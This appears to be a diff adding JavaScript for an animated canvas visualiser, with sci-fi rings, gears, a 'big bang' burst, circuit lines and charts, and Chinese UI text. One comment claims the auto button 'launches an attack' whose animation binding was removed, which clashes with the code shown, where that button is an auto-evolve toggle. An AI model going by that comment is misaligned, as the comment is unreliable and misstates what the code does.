+          if (i < activeCount) {
+            items[i].classList.add("active");
+            fills[i].style.width = Math.min(98, nodesData[i].load + idx * 11) + "%";
+          } else {
+            items[i].classList.remove("active");
+            fills[i].style.width = nodesData[i].load + "%";
+          }
+        }
+      }
+
+      function triggerEvolve() {
+        if (targetEvo < MAX_GEAR) {
+          targetEvo += 1;
+          evoVelocity += 2.6;
+          spawnShockwave();
+          if (targetEvo === MAX_GEAR) {
+            triggerBigBang();
+            pushLog("<b style='color:#f0abfc'>警告：奇点突破临界值！触发全屏宇宙大爆炸！</b>");
+          } else {
+            pushLog("向外生长 -> <b style='color:#00ff9d'>" + stageInfos[targetEvo].title + "</b>");
+          }
+        } else {
+          triggerBigBang();
+          evoVelocity += 1.5;
+          pushLog("<b style='color:#f0abfc'>重新引爆终极奇点超新星脉冲！</b>");
+        }
+        updateUI();
+      }
+
+      function triggerDevolve() {
+        if (targetEvo > 0) {
+          targetEvo -= 1;
+          evoVelocity -= 2.2;
+          bigBang.active = false;
+          spawnShockwave();
+          pushLog("收缩降阶 -> <b style='color:#fbbf24'>" + stageInfos[targetEvo].title + "</b>");
+          updateUI();
+        }
+      }
+
+      canvas.onclick = triggerEvolve;
+      document.getElementById("btnDevolve").onclick = triggerDevolve;
+
+      document.getElementById("btnReset").onclick = function () {
+        targetEvo = 0;
+        evoVelocity = -2.8;
+        bigBang.active = false;
+        autoEvolve = false;
+        document.getElementById("btnAuto").innerText = "自动连续进化：关";
+        spawnShockwave();
+        pushLog("执行坍缩指令，结构收束回 Level 1 奇点内核。");
+        updateUI();
+      };
+
+      // btnAuto 只做「发起攻击」，动画绑定已移除（历史遗留 bug：动画覆盖了攻击）。
+
+      document.getElementById("btnTheme").onclick = function () {
+        themeIndex = (themeIndex + 1) % themes.length;
+        pushLog("切换全息光谱至方案 #0" + (themeIndex + 1));
+      };
+
+      function drawPolygon(radius, sides, rotation, color, lw, alpha, dash) {
+        if (alpha <= 0.01) return;
+        ctx.save();
+        ctx.rotate(rotation);
+        ctx.globalAlpha = alpha;
+        ctx.beginPath();
+        if (dash) ctx.setLineDash(dash);
+        for (var i = 0; i <= sides; i++) {
+          var a = (i * 2 * Math.PI) / sides;
+          var x = Math.cos(a) * radius;
+          var y = Math.sin(a) * radius;
+          if (i === 0) ctx.moveTo(x, y);
+          else ctx.lineTo(x, y);
+        }
+        ctx.strokeStyle = color;
+        ctx.lineWidth = lw;
+        ctx.stroke();
+        ctx.restore();
+      }
+
+      function drawTicks(rIn, rOut, count, rot, color, alpha, lw) {
+        if (alpha <= 0.01) return;
+        ctx.save();
+        ctx.rotate(rot);
+        ctx.globalAlpha = alpha;
+        ctx.strokeStyle = color;
+        ctx.lineWidth = lw || 1.2;
+        for (var i = 0; i < count; i++) {
+          var a = (i * Math.PI * 2) / count;
+          var major = i % 4 === 0;
+          var ro = major ? rOut + (rOut - rIn) * 0.35 : rOut;
+          ctx.beginPath();
+          ctx.moveTo(Math.cos(a) * rIn, Math.sin(a) * rIn);
+          ctx.lineTo(Math.cos(a) * ro, Math.sin(a) * ro);
+          ctx.stroke();
+        }
+        ctx.restore();
+      }
+
+      function drawArcs(radius, count, gap, rotation, color, lw, alpha) {
+        if (alpha <= 0.01) return;
+        ctx.save();
+        ctx.rotate(rotation);
+        ctx.globalAlpha = alpha;
+        ctx.strokeStyle = color;
+        ctx.lineWidth = lw;
+        var step = (Math.PI * 2) / count;
+        var len = step * (1 - gap);
+        for (var i = 0; i < count; i++) {
+          ctx.beginPath();
+          ctx.arc(0, 0, radius, i * step, i * step + len);
+          ctx.stroke();
+        }
+        ctx.restore();
+      }
+
+      function drawArcTickGroups(rIn, rOut, groups, ticksPerGroup, rot, color, alpha) {
+        if (alpha <= 0.01) return;
+        ctx.save();
+        ctx.rotate(rot);
+        ctx.globalAlpha = alpha;
+        ctx.strokeStyle = color;
+        ctx.lineWidth = 1.3;
+        var groupStep = (Math.PI * 2) / groups;
+        var span = groupStep * 0.42;
+        for (var g = 0; g < groups; g++) {
+          var startA = g * groupStep;
+          for (var t = 0; t <= ticksPerGroup; t++) {
+            var a = startA + (t / ticksPerGroup) * span;
+            ctx.beginPath();
+            ctx.moveTo(Math.cos(a) * rIn, Math.sin(a) * rIn);
+            ctx.lineTo(Math.cos(a) * rOut, Math.sin(a) * rOut);
+            ctx.stroke();
+          }
+        }
+        ctx.restore();
+      }
+
+      function drawGimbalRing(rx, ry, tiltAngle, spinAngle, color, lw, alpha) {
+        if (alpha <= 0.01) return;
+        ctx.save();
+        ctx.rotate(tiltAngle);
+        ctx.globalAlpha = alpha;
+        ctx.strokeStyle = color;
+        ctx.lineWidth = lw;
+        ctx.beginPath();
+        ctx.ellipse(0, 0, rx, ry, 0, 0, Math.PI * 2);
+        ctx.stroke();
+
+        var bx = Math.cos(spinAngle) * rx;
+        var by = Math.sin(spinAngle) * ry;
+        ctx.fillStyle = "#ffffff";
+        ctx.beginPath();
+        ctx.arc(bx, by, 3.6, 0, Math.PI * 2);
+        ctx.fill();
+        ctx.restore();
+      }
+
+      // Level 1：等离子脉动核心 + 电弧丝 + 双层发光刻度环
+      function drawLevel1Core(rBase, rot, rot2, pulse, theme, alpha) {
+        ctx.save();
+        ctx.globalAlpha = alpha;
+
+        var corePulse = rBase * (0.36 + Math.sin(pulse * 1.4) * 0.04);
+        var coreGrad = ctx.createRadialGradient(0, 0, 0, 0, 0, corePulse * 1.85);
+        coreGrad.addColorStop(0, "rgba(255, 255, 255, 0.85)");
+        coreGrad.addColorStop(0.45, "rgba(0, 240, 255, 0.38)");
+        coreGrad.addColorStop(1, "transparent");
+        ctx.fillStyle = coreGrad;
+        ctx.beginPath();
+        ctx.arc(0, 0, corePulse * 1.85, 0, Math.PI * 2);
+        ctx.fill();
+
+        for (var e = 0; e < 3; e++) {
+          var ea = rot * 2.4 + (e * Math.PI * 2) / 3;
+          ctx.beginPath();
+          ctx.arc(0, 0, corePulse * 0.92, ea, ea + Math.PI * 0.75);
+          ctx.strokeStyle = e === 0 ? "#ffffff" : theme.primary;
+          ctx.lineWidth = 1.7;
+          ctx.stroke();
+        }
+
+        ctx.strokeStyle = theme.primary;
+        ctx.lineWidth = 2.6;
+        ctx.shadowBlur = 14;
+        ctx.shadowColor = theme.primary;
+        ctx.beginPath();
+        ctx.arc(0, 0, rBase * 0.64, 0, Math.PI * 2);
+        ctx.stroke();
+
+        drawArcs(rBase * 0.72, 4, 0.35, rot2 * 1.6, theme.secondary, 2.2, 0.9);
+        drawTicks(rBase * 0.78, rBase * 0.92, 48, -rot * 0.6, theme.primary, 0.95, 1.2);
+
+        ctx.strokeStyle = theme.primary;
+        ctx.lineWidth = 1.4;
+        ctx.beginPath();
+        ctx.arc(0, 0, rBase * 0.98, 0, Math.PI * 2);
+        ctx.stroke();
+
+        drawTicks(rBase * 1.03, rBase * 1.18, 64, rot * 0.45, theme.primary, 0.85, 1.2);
+        ctx.beginPath();
+        ctx.arc(0, 0, rBase * 1.24, 0, Math.PI * 2);
+        ctx.strokeStyle = "#a5f3fc";
+        ctx.lineWidth = 1.8;
+        ctx.stroke();
+
+        ctx.restore();
+      }
+
+      // Level 2：16格辐射扇形环 + 六边形晶格 + 双轴3D陀螺仪光轨
+      function drawLevel2Sectors(rIn, rOut, rot, rot2, rot3, theme, weight) {
+        if (weight <= 0.01) return;
+        var alpha = Math.min(1, weight);
+        var curOut = rIn + (rOut - rIn) * Math.min(1.08, weight);
+        ctx.save();
+        ctx.globalAlpha = alpha;
+
+        ctx.save();
+        ctx.rotate(rot);
+        var count = 16;
+        var step = (Math.PI * 2) / count;
+        for (var i = 0; i < count; i++) {
+          var a0 = i * step + 0.025;
+          var a1 = (i + 1) * step - 0.025;
+          ctx.beginPath();
+          ctx.arc(0, 0, curOut, a0, a1);
+          ctx.arc(0, 0, rIn, a1, a0, true);
+          ctx.closePath();
+
+          ctx.fillStyle = i % 2 === 0 ? "rgba(0, 210, 255, 0.28)" : "rgba(0, 120, 220, 0.14)";
+          ctx.fill();
+          ctx.strokeStyle = theme.primary;
+          ctx.lineWidth = 1.4;
+          ctx.stroke();
+        }
+        ctx.beginPath();
+        ctx.arc(0, 0, curOut + 4, 0, Math.PI * 2);
+        ctx.strokeStyle = "#a5f3fc";
+        ctx.lineWidth = 1.8;
+        ctx.stroke();
+        ctx.restore();
+
+        drawPolygon(curOut * 1.06, 6, -rot * 1.2, theme.primary, 1.8, alpha * 0.9);
+        drawPolygon(curOut * 0.98, 6, rot * 1.2 + Math.PI / 6, theme.secondary, 1.4, alpha * 0.85, [6, 4]);
+        for (var v = 0; v < 6; v++) {
+          var va = -rot * 1.2 + (v * Math.PI) / 3;
+          ctx.fillStyle = "#ffffff";
+          ctx.beginPath();
+          ctx.arc(Math.cos(va) * curOut * 1.06, Math.sin(va) * curOut * 1.06, 3.2 * alpha, 0, Math.PI * 2);
+          ctx.fill();
+        }
+
+        drawGimbalRing(curOut * 1.26, curOut * 0.44, rot3 * 0.65, rot2 * 2.2, theme.primary, 1.6, alpha * 0.9);
+        drawGimbalRing(curOut * 1.26, curOut * 0.44, rot3 * 0.65 + Math.PI / 2, -rot * 2.2, theme.secondary, 1.6, alpha * 0.9);
+
+        ctx.restore();
+      }
+
+      // Level 3：发光青环与分组 >>>>>>> 箭羽涡轮 + 高能脉冲断弧
+      function drawLevel3Chevrons(rIn, rOut, rot, rot2, theme, weight) {
+        if (weight <= 0.01) return;
+        var alpha = Math.min(1, weight);
+        var curOut = rIn + (rOut - rIn) * Math.min(1.08, weight);
+        var midR = (rIn + curOut) / 2;
+
+        ctx.save();
+        ctx.globalAlpha = alpha;
+
+        ctx.beginPath();
+        ctx.arc(0, 0, curOut, 0, Math.PI * 2);
+        ctx.arc(0, 0, rIn, Math.PI * 2, 0, true);
+        ctx.fillStyle = "rgba(0, 240, 255, 0.30)";
+        ctx.fill();
+
+        ctx.strokeStyle = "#ffffff";
+        ctx.lineWidth = 2.0;
+        ctx.beginPath();
+        ctx.arc(0, 0, rIn, 0, Math.PI * 2);
+        ctx.stroke();
+        ctx.beginPath();
+        ctx.arc(0, 0, curOut, 0, Math.PI * 2);
+        ctx.stroke();
+
+        ctx.save();
+        ctx.rotate(rot);
+        ctx.strokeStyle = "#ffffff";
+        ctx.lineWidth = 1.8;
+        var totalChevrons = 48;
+        var chevSize = (curOut - rIn) * 0.30;
+        for (var i = 0; i < totalChevrons; i++) {
+          if (i % 8 >= 6) continue;
+          var a = (i * Math.PI * 2) / totalChevrons;
+          ctx.save();
+          ctx.rotate(a);
+          ctx.translate(midR, 0);
+          ctx.rotate(Math.PI / 2);
+          ctx.beginPath();
+          ctx.moveTo(-chevSize, -chevSize * 0.7);
+          ctx.lineTo(0, chevSize * 0.5);
+          ctx.lineTo(chevSize, -chevSize * 0.7);
+          ctx.stroke();
+          ctx.restore();
+        }
+        ctx.restore();
+
+        drawArcs(curOut + 5, 6, 0.32, rot2 * 1.8, theme.secondary, 2.4, alpha * 0.9);
+
+        ctx.restore();
+      }
+
+      // Level 4：24齿重型机械梯形齿圈 + 局部刻度弧 + 4颗自转全息卫星方舱
+      function drawLevel4Gear(rRoot, rTip, rot, rot2, theme, weight, withSatellites) {
+        if (weight <= 0.01) return;
+        var alpha = Math.min(1, weight);
+        var curTip = rRoot + (rTip - rRoot) * Math.min(1.08, weight);
+
+        ctx.save();
+        ctx.globalAlpha = alpha;
+
+        ctx.save();
+        ctx.rotate(rot);
+        var teeth = 24;
+        var step = (Math.PI * 2) / teeth;
+        ctx.beginPath();
+        for (var i = 0; i < teeth; i++) {
+          var a0 = i * step;
+          var a1 = a0 + step * 0.16;
+          var a2 = a0 + step * 0.56;
+          var a3 = a0 + step * 0.72;
+          if (i === 0) ctx.moveTo(Math.cos(a0) * rRoot, Math.sin(a0) * rRoot);
+          else ctx.lineTo(Math.cos(a0) * rRoot, Math.sin(a0) * rRoot);
+          ctx.lineTo(Math.cos(a1) * curTip, Math.sin(a1) * curTip);
+          ctx.lineTo(Math.cos(a2) * curTip, Math.sin(a2) * curTip);
+          ctx.lineTo(Math.cos(a3) * rRoot, Math.sin(a3) * rRoot);
+        }
+        ctx.closePath();
+        ctx.fillStyle = "rgba(0, 190, 255, 0.32)";
+        ctx.fill();
+        ctx.strokeStyle = theme.primary;
+        ctx.lineWidth = 2.0;
+        ctx.stroke();
+        ctx.restore();
+
+        drawArcTickGroups(curTip + 3, curTip + 11, 4, 14, -rot * 1.4, "#a5f3fc", alpha * 0.95);
+
+        if (withSatellites) {
+          var satR = curTip + 14;
+          drawArcs(satR, 4, 0.18, rot2 * 1.1, theme.secondary, 1.4, alpha * 0.75);
+          for (var j = 0; j < 4; j++) {
+            var sa = rot2 * 1.4 + (j * Math.PI) / 2;
+            var sx = Math.cos(sa) * satR;
+            var sy = Math.sin(sa) * satR;
+            ctx.save();
+            ctx.translate(sx, sy);
+            ctx.rotate(-sa * 2);
+            ctx.strokeStyle = "#ffffff";
+            ctx.lineWidth = 1.6;
+            ctx.strokeRect(-6, -6, 12, 12);
+            ctx.fillStyle = theme.primary;
+            ctx.fillRect(-3, -3, 6, 6);
+            ctx.restore();
+          }
+        }
+
+        ctx.restore();
+      }
+
+      // Level 5：三道高亮同心光轨 + 错落发光矩形块 + 十二边形外围能量框
+      function drawLevel5Tracks(rIn, rOut, rot, rot2, theme, weight) {
+        if (weight <= 0.01) return;
+        var alpha = Math.min(1, weight);
+        var curOut = rIn + (rOut - rIn) * Math.min(1.08, weight);
+        var rMid = (rIn + curOut) / 2;
+
+        ctx.save();
+        ctx.globalAlpha = alpha;
+
+        var radii = [rIn, rMid, curOut];
+        for (var r = 0; r < radii.length; r++) {
+          ctx.beginPath();
+          ctx.arc(0, 0, radii[r], 0, Math.PI * 2);
+          ctx.strokeStyle = r === 1 ? "#ffffff" : theme.primary;
+          ctx.lineWidth = r === 1 ? 2.4 : 1.6;
+          ctx.stroke();
+        }
+
+        ctx.save();
+        ctx.rotate(rot);
+        var blocks = 24;
+        var bStep = (Math.PI * 2) / blocks;
+        for (var i = 0; i < blocks; i++) {
+          if (i % 3 === 0) continue;
+          var a0 = i * bStep + 0.02;
+          var a1 = (i + 1) * bStep - 0.02;
+          var inner = i % 2 === 0 ? rIn + 2 : rMid + 2;
+          var outer = i % 2 === 0 ? rMid - 2 : curOut - 2;
+          ctx.beginPath();
+          ctx.arc(0, 0, outer, a0, a1);
+          ctx.arc(0, 0, inner, a1, a0, true);
+          ctx.closePath();
+          ctx.fillStyle = i % 2 === 0 ? "rgba(0, 240, 255, 0.42)" : "rgba(217, 70, 239, 0.35)";
+          ctx.fill();
+        }
+        ctx.restore();
+
+        drawPolygon(curOut + 8, 12, rot2 * 0.7, theme.secondary, 1.6, alpha * 0.85);
+        drawTicks(curOut + 10, curOut + 16, 90, -rot * 0.5, theme.primary, alpha * 0.75, 1.1);
+
+        ctx.restore();
+      }
+
+      // Level 6：外部高低交错建筑网格装甲 + 四向圆点电路引线 + 角落HUD
+      function drawLevel6Architect(rIn, rOut, rot, theme, weight) {
+        if (weight <= 0.01) return;
+        var alpha = Math.min(1, weight);
+        var curOut = rIn + (rOut - rIn) * Math.min(1.06, weight);
+        var rMid = (rIn + curOut) * 0.52;
+
+        ctx.save();
+        ctx.globalAlpha = alpha;
+
+        drawLevel4Gear(curOut * 0.95, curOut * 1.18, -rot * 0.25, 0, "rgba(0, 120, 220, 0.22)", alpha * 0.45, false);
+
+        ctx.save();
+        ctx.rotate(rot);
+        var segs = 28;
+        var step = (Math.PI * 2) / segs;
+        for (var i = 0; i < segs; i++) {
+          var a0 = i * step;
+          var a1 = (i + 1) * step;
+          var aHalf = (a0 + a1) / 2;
+
+          ctx.beginPath();
+          ctx.arc(0, 0, rMid, a0, a1);
+          ctx.arc(0, 0, rIn, a1, a0, true);
+          ctx.closePath();
+          ctx.fillStyle = i % 2 === 0 ? "rgba(0, 210, 255, 0.22)" : "rgba(0, 130, 220, 0.12)";
+          ctx.fill();
+          ctx.strokeStyle = theme.primary;
+          ctx.lineWidth = 1.6;
+          ctx.stroke();
+
+          var outerTop = i % 3 === 0 ? curOut * 1.04 : curOut * 0.96;
+          ctx.beginPath();
+          ctx.arc(0, 0, outerTop, aHalf, aHalf + step);
+          ctx.arc(0, 0, rMid * 0.96, aHalf + step, aHalf, true);
+          ctx.closePath();
+          ctx.fillStyle = "rgba(0, 240, 255, 0.16)";
+          ctx.fill();
+          ctx.strokeStyle = "#7dd3fc";
+          ctx.lineWidth = 1.5;
+          ctx.stroke();
+        }
+        ctx.restore();
+
+        ctx.save();
+        ctx.strokeStyle = theme.primary;
+        ctx.fillStyle = theme.primary;
+        ctx.lineWidth = 2.4;
+        ctx.shadowBlur = 10;
+        ctx.shadowColor = theme.primary;
+
+        var u = curOut;
+        var traces = [
+          [ [0, -u * 0.15], [0, -u * 1.12], [-u * 0.48, -u * 1.12], [-u * 0.62, -u * 1.24] ],
+          [ [u * 0.35, -u * 0.35], [u * 0.85, -u * 0.85], [u * 1.12, -u * 0.85] ],
+          [ [-u * 0.12, 0], [-u * 1.05, 0], [-u * 1.05, u * 0.45], [-u * 1.28, u * 0.45] ],
+          [ [0, u * 0.15], [0, u * 1.14], [u * 0.82, u * 1.14], [u * 1.22, u * 0.82] ]
+        ];
+
+        for (var t = 0; t < traces.length; t++) {
+          var pts = traces[t];
+          ctx.beginPath();
+          ctx.moveTo(pts[0][0], pts[0][1]);
+          for (var p = 1; p < pts.length; p++) {
+            ctx.lineTo(pts[p][0], pts[p][1]);
+          }
+          ctx.stroke();
+
+          var endPt = pts[pts.length - 1];
+          ctx.beginPath();
+          ctx.arc(endPt[0], endPt[1], 7, 0, Math.PI * 2);
+          ctx.fill();
+        }
+        ctx.restore();
+
+        ctx.save();
+        ctx.fillStyle = theme.primary;
+        var barWidths = [38, 56, 26, 44, 18, 10];
+        for (var b = 0; b < barWidths.length; b++) {
+          ctx.fillRect(-u * 1.32, -u * 1.2 + b * 11, barWidths[b], 6);
+        }
+        var dashCount = 34;
+        var totalW = u * 2.4;
+        var startX = -totalW / 2;
+        for (var d = 0; d < dashCount; d++) {
+          ctx.fillRect(startX + d * (totalW / dashCount), u * 1.26, 4, 9);
+        }
+        ctx.restore();
+
+        ctx.restore();
+      }
+
+      // Level 7：全屏宇宙大爆炸 -> 冷却回缩锁定紫青超频圣光
+      function renderLevel7BigBangAndCorona(centerX, centerY, baseTargetR, rot, theme, weight, dt) {
+        bangCtx.clearRect(0, 0, bangCanvas.width, bangCanvas.height);
+        if (weight <= 0.01 && !bigBang.active) return;
+
+        var screenDiag = Math.hypot(bangCanvas.width, bangCanvas.height);
+        var expansionMult = 1.0;
+        var flashAlpha = 0;
+        var rayLengthMult = 1.0;
+
+        if (bigBang.active) {
+          bigBang.t += dt;
+          var t = bigBang.t;
+          if (t < 0.18) {
+            var p1 = t / 0.18;
+            expansionMult = 1.0 - 0.65 * Math.sin(p1 * Math.PI * 0.5);
+            flashAlpha = p1 * 0.35;
+          } else if (t < 0.72) {
+            var p2 = (t - 0.18) / 0.54;
+            var easeOut = 1 - Math.pow(1 - p2, 3);
+            expansionMult = 0.35 + 3.05 * easeOut;
+            flashAlpha = Math.max(0, 0.92 * (1 - p2 * 0.85));
+            rayLengthMult = 1.0 + 2.8 * easeOut;
+          } else if (t < bigBang.duration) {
+            var p3 = (t - 0.72) / (bigBang.duration - 0.72);
+            var coolEase = Math.pow(1 - p3, 2.4) * Math.cos(p3 * Math.PI * 1.5);
+            expansionMult = 1.0 + 2.4 * Math.max(0, coolEase);
+            flashAlpha = Math.max(0, 0.14 * (1 - p3));
+            rayLengthMult = 1.0 + 2.8 * Math.pow(1 - p3, 2.0);
+          } else {
+            bigBang.active = false;
+            expansionMult = 1.0;
+          }
+        }
+
+        var alpha = Math.min(1, weight);
+        var settledR = baseTargetR * 1.05;
+        var currentR = settledR * expansionMult;
+
+        bangCtx.save();
+        bangCtx.globalCompositeOperation = "lighter";
+
+        if (flashAlpha > 0.005) {
+          var fullGrad = bangCtx.createRadialGradient(centerX, centerY, 0, centerX, centerY, screenDiag * 0.85);
+          fullGrad.addColorStop(0, "rgba(255, 255, 255, " + flashAlpha + ")");
+          fullGrad.addColorStop(0.35, "rgba(0, 240, 255, " + (flashAlpha * 0.85) + ")");
+          fullGrad.addColorStop(0.7, "rgba(217, 70, 239, " + (flashAlpha * 0.65) + ")");
+          fullGrad.addColorStop(1, "rgba(15, 23, 42, " + (flashAlpha * 0.3) + ")");
+          bangCtx.fillStyle = fullGrad;
+          bangCtx.fillRect(0, 0, bangCanvas.width, bangCanvas.height);
+        }
+
+        bangCtx.translate(centerX, centerY);
+        bangCtx.globalAlpha = alpha;
+
+        bangCtx.save();
+        bangCtx.shadowBlur = 28 * expansionMult;
+        bangCtx.shadowColor = "#d946ef";
+        bangCtx.strokeStyle = "#e879f9";
+        bangCtx.lineWidth = 4.2 * Math.min(2.2, expansionMult);
+        bangCtx.beginPath();
+        bangCtx.arc(0, 0, currentR, 0, Math.PI * 2);
+        bangCtx.stroke();
+
+        bangCtx.strokeStyle = "#ffffff";
+        bangCtx.lineWidth = 1.8 * Math.min(1.8, expansionMult);
+        bangCtx.beginPath();
+        bangCtx.arc(0, 0, currentR * 0.965, 0, Math.PI * 2);
+        bangCtx.stroke();
+
+        if (expansionMult > 1.05) {
+          bangCtx.strokeStyle = "rgba(0, 240, 255, " + Math.min(0.85, (expansionMult - 1) * 0.5) + ")";
+          bangCtx.lineWidth = 6;
+          bangCtx.beginPath();
+          bangCtx.arc(0, 0, currentR * 1.18, 0, Math.PI * 2);
+          bangCtx.stroke();
+        }
+        bangCtx.restore();
+
+        bangCtx.save();
+        bangCtx.rotate(rot * 0.35);
+        var rayLen = Math.max(currentR * 1.45, screenDiag * 0.45 * rayLengthMult);
+        for (var i = 0; i < 16; i++) {
+          var a = (i * Math.PI) / 8;
+          var grad = bangCtx.createLinearGradient(0, 0, Math.cos(a) * rayLen, Math.sin(a) * rayLen);
+          grad.addColorStop(0, "rgba(255, 255, 255, 0.98)");
+          grad.addColorStop(0.45, "rgba(0, 240, 255, 0.55)");
+          grad.addColorStop(0.8, "rgba(217, 70, 239, 0.25)");
+          grad.addColorStop(1, "transparent");
+
+          bangCtx.strokeStyle = grad;
+          bangCtx.lineWidth = (i % 2 === 0 ? 1.8 : 1.0) * Math.min(2.0, expansionMult);
+          bangCtx.beginPath();
+          bangCtx.moveTo(0, 0);
+          bangCtx.lineTo(Math.cos(a) * rayLen, Math.sin(a) * rayLen);
+          bangCtx.stroke();
+        }
+        bangCtx.restore();
+
+        var flareR = settledR * 0.42 * Math.min(2.5, expansionMult);
+        var coreGrad = bangCtx.createRadialGradient(0, 0, 0, 0, 0, flareR);
+        coreGrad.addColorStop(0, "#ffffff");
+        coreGrad.addColorStop(0.3, "rgba(224, 242, 254, 0.95)");
+        coreGrad.addColorStop(0.65, "rgba(0, 240, 255, 0.4)");
+        coreGrad.addColorStop(1, "transparent");
+        bangCtx.fillStyle = coreGrad;
+        bangCtx.beginPath();
+        bangCtx.arc(0, 0, flareR, 0, Math.PI * 2);
+        bangCtx.fill();
+
+        var crossLen = currentR * 1.25;
+        bangCtx.fillStyle = "rgba(255, 255, 255, 0.9)";
+        bangCtx.beginPath();
+        bangCtx.ellipse(0, 0, crossLen, 2.5 * Math.min(2.5, expansionMult), 0, 0, Math.PI * 2);
+        bangCtx.fill();
+        bangCtx.beginPath();
+        bangCtx.ellipse(0, 0, 2.5 * Math.min(2.5, expansionMult), crossLen, 0, 0, Math.PI * 2);
+        bangCtx.fill();
+
+        for (var s = bangSparks.length - 1; s >= 0; s--) {
+          var sp = bangSparks[s];
+          sp.dist += sp.speed * dt;
+          sp.speed *= Math.exp(-1.6 * dt);
+          var spAlpha = Math.max(0, 1 - sp.dist / (screenDiag * 0.75));
+          if (spAlpha <= 0.02) {
+            bangSparks.splice(s, 1);
+            continue;
+          }
+          bangCtx.fillStyle = sp.isPurple ? "#e879f9" : "#ffffff";
+          bangCtx.globalAlpha = spAlpha;
+          bangCtx.beginPath();
+          bangCtx.arc(Math.cos(sp.angle) * sp.dist, Math.sin(sp.angle) * sp.dist, sp.size, 0, Math.PI * 2);
+          bangCtx.fill();
+        }
+
+        bangCtx.restore();
+      }
+
+      // 全屏神经电路脉冲束
+      function drawCircuitLinks(theme, evoWeight, phase) {
+        bgCtx.clearRect(0, 0, bgCanvas.width, bgCanvas.height);
+        if (evoWeight <= 0.05) return;
+
+        var stageRect = stageEl.getBoundingClientRect();
+        var centerX = stageRect.left + cx;
+        var centerY = stageRect.top + cy;
+        var outerR = maxR * 0.76;
+
+        var leftRect = document.getElementById("leftCol").getBoundingClientRect();
+        var rightRect = document.getElementById("rightCol").getBoundingClientRect();
+
+        bgCtx.save();
+        bgCtx.globalAlpha = Math.min(0.75, evoWeight * 0.75);
+        bgCtx.strokeStyle = theme.primary;
+        bgCtx.lineWidth = 1.3;
+
+        var targets = [
+          { sx: centerX - outerR * 0.85, sy: centerY - outerR * 0.45, ex: leftRect.right, ey: leftRect.top + 120 },
+          { sx: centerX - outerR * 0.85, sy: centerY + outerR * 0.45, ex: leftRect.right, ey: leftRect.bottom - 110 },
+          { sx: centerX + outerR * 0.85, sy: centerY - outerR * 0.45, ex: rightRect.left, ey: rightRect.top + 120 },
+          { sx: centerX + outerR * 0.85, sy: centerY + outerR * 0.45, ex: rightRect.left, ey: rightRect.bottom - 110 }
+        ];
+
+        var pulseT = (phase * 0.48) % 1;
+
+        for (var i = 0; i < targets.length; i++) {
+          var t = targets[i];
+          var midX = (t.sx + t.ex) / 2;
+          bgCtx.beginPath();
+          bgCtx.moveTo(t.sx, t.sy);
+          bgCtx.lineTo(midX, t.ey);
+          bgCtx.lineTo(t.ex, t.ey);
+          bgCtx.stroke();
+
+          bgCtx.fillStyle = theme.secondary;
+          bgCtx.beginPath();
+          bgCtx.arc(t.sx, t.sy, 3.2, 0, Math.PI * 2);
+          bgCtx.arc(t.ex, t.ey, 3.2, 0, Math.PI * 2);
+          bgCtx.fill();
+
+          var px, py;
+          if (pulseT < 0.5) {
+            var p1 = pulseT * 2;
+            px = t.sx + (midX - t.sx) * p1;
+            py = t.sy + (t.ey - t.sy) * p1;
+          } else {
+            var p2 = (pulseT - 0.5) * 2;
+            px = midX + (t.ex - midX) * p2;
+            py = t.ey;
+          }
+          bgCtx.fillStyle = "#ffffff";
+          bgCtx.beginPath();
+          bgCtx.arc(px, py, 2.5, 0, Math.PI * 2);
+          bgCtx.fill();
+        }
+        bgCtx.restore();
+      }
+
+      // 两侧迷你图表渲染
+      function drawMiniCharts(theme, phase, evo) {
+        var ww = waveCanvas.width, wh = waveCanvas.height;
+        if (ww > 0 && wh > 0) {
+          waveCtx.clearRect(0, 0, ww, wh);
+          waveCtx.beginPath();
+          waveCtx.strokeStyle = theme.primary;
+          waveCtx.lineWidth = 1.5;
+          for (var x = 0; x < ww; x += 3) {
+            var amp = (5 + evo * 2.2) * Math.sin(x * 0.05 + phase * 3) * Math.cos(x * 0.02 - phase);
+            var y = wh / 2 + amp;
+            if (x === 0) waveCtx.moveTo(x, y);
+            else waveCtx.lineTo(x, y);
+          }
+          waveCtx.stroke();
+        }
+
+        var tw = teleCanvas.width, th = teleCanvas.height;
+        if (tw > 0 && th > 0) {
+          teleCtx.clearRect(0, 0, tw, th);
+          teleCtx.strokeStyle = "rgba(0, 240, 255, 0.08)";
+          teleCtx.lineWidth = 1;
+          for (var gy = 15; gy < th; gy += 18) {
+            teleCtx.beginPath();
+            teleCtx.moveTo(0, gy);
+            teleCtx.lineTo(tw, gy);
+            teleCtx.stroke();
+          }
+
+          teleCtx.beginPath();
+          var stepX = tw / (teleHistory.length - 1);
+          for (var i = 0; i < teleHistory.length; i++) {
+            var px = i * stepX;
+            var py = th - 8 - teleHistory[i] * (th - 18);
+            if (i === 0) teleCtx.moveTo(px, py);
+            else teleCtx.lineTo(px, py);
+          }
+          teleCtx.strokeStyle = theme.primary;
+          teleCtx.lineWidth = 2;
+          teleCtx.stroke();
+
+          teleCtx.lineTo(tw, th);
+          teleCtx.lineTo(0, th);
+          teleCtx.closePath();
+          var areaGrad = teleCtx.createLinearGradient(0, 0, 0, th);
+          areaGrad.addColorStop(0, "rgba(0, 240, 255, 0.28)");
+          areaGrad.addColorStop(1, "rgba(0, 240, 255, 0.0)");
+          teleCtx.fillStyle = areaGrad;
+          teleCtx.fill();
+        }
+      }
+
+      var lastTime = Date.now();
+      var autoTimer = 0;
+      var sampleTimer = 0;
+
+      function loop() {
+        syncCanvasSizes();
+
+        var now = Date.now();
+        var dt = Math.min((now - lastTime) / 1000, 0.1);
+        lastTime = now;
+
+        if (autoEvolve) {
+          autoTimer += dt;
+          var waitTime = targetEvo === MAX_GEAR ? 3.2 : 2.1;
+          if (autoTimer > waitTime) {
+            autoTimer = 0;
+            if (targetEvo < MAX_GEAR) {
+              targetEvo += 1;
+              evoVelocity += 2.6;
+              spawnShockwave();
+              if (targetEvo === MAX_GEAR) triggerBigBang();
+            } else {
+              targetEvo = 0;
+              evoVelocity -= 2.8;
+              bigBang.active = false;
+              spawnShockwave();
+            }
+            updateUI();
+          }
+        }
+
+        var stiffness = 19.0;
+        var damping = 6.2;
+        var force = (targetEvo - currentEvo) * stiffness;
+        evoVelocity = (evoVelocity + force * dt) * Math.exp(-damping * dt);
+        currentEvo += evoVelocity * dt;
+        if (currentEvo < 0) currentEvo = 0;
+
+        var burst = Math.abs(evoVelocity) * 2.2;
+        var bangBoost = bigBang.active && bigBang.t < 0.85 ? 3.5 : 0;
+        var speed = 0.52 + currentEvo * 0.42 + burst + bangBoost;
+
+        angle1 += speed * dt;
+        angle2 -= speed * 1.45 * dt;
